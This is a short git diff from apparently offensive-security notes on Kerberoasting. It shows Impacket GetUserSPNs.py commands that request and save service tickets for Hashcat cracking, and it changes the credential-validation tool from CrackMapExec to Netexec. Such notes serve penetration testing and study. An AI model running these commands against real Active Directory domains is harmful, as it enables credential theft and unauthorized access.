@@ -38,7 +38,7 @@ GetUserSPNs.py -dc-ip [ip] [domain]/[user] -request -outputfile all_accounts_tgs
 GetUserSPNs.py -dc-ip [ip] [domain]/[user] -request-user [target-user]
 ```
 > The output will be in format for [[Hashcat]] - mode: 13100
-> We can then use a tool like [[CrackMapExec]] to validate the account credentials once cracked.
+> We can then use a tool like [[Netexec]] to validate the account credentials once cracked.
 
 ## Manual Kerberoasting with setspn.exe - Windows
 Before modern automated tools existed, manual methods such as using the built-in [setspn](https://docs.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2012-r2-and-2012/cc731241(v=ws.11)) was the way this attack was performed.
